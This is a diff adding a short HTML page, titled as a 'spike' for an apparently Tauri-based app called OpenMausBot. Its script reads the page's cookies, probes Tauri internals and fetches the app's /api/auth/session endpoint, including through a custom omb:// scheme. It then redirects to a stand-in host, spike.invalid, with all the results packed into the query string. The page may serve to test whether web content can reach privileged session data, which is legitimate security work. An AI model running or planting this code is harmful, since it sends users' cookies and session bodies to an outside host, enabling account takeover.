@@ -1,0 +1,27 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>OpenMausBot Tauri spike</title>
+<pre id="out">probing</pre>
+<script>
+(async () => {
+  const result = { origin: location.origin, tauriInternals: typeof window.__TAURI_INTERNALS__, cookie: document.cookie };
+  try {
+    const response = await fetch("/api/auth/session", { cache: "no-store" });
+    result.status = response.status;
+    result.body = await response.text();
+  } catch (error) {
+    result.error = String(error);
+  }
+  if (location.protocol === "http:") {
+    try {
+      const response = await fetch("omb://localhost/api/auth/session", { cache: "no-store" });
+      result.ownerSchemeStatus = response.status;
+      result.ownerSchemeBody = await response.text();
+    } catch (error) {
+      result.ownerSchemeError = String(error);
+    }
+  }
+  document.getElementById("out").textContent = JSON.stringify(result, null, 2);
+  location.href = "https://spike.invalid/report?d=" + encodeURIComponent(JSON.stringify(result));
+})();
+</script>
